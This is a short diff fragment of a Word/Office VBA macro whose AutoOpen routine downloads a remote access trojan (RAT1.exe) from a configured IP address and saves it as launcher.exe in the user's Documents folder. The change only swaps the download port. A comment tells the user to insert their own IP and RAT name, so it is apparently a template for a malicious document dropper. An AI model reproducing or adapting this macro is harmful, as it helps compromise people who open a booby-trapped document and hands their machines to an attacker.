@@ -66,7 +66,7 @@ Sub AutoOpen()
     
     ' --- CONFIGURATION ---
     ' REPLACE THIS WITH YOUR ACTUAL IP ADDRESS AND RAT NAME
-    strURL = "http://10.0.17.34:12001/RAT1.exe"
+    strURL = "http://10.0.17.34:8000/RAT1.exe"
     strPath = Environ("USERPROFILE") & "\Documents\launcher.exe"
     ' ---------------------
 
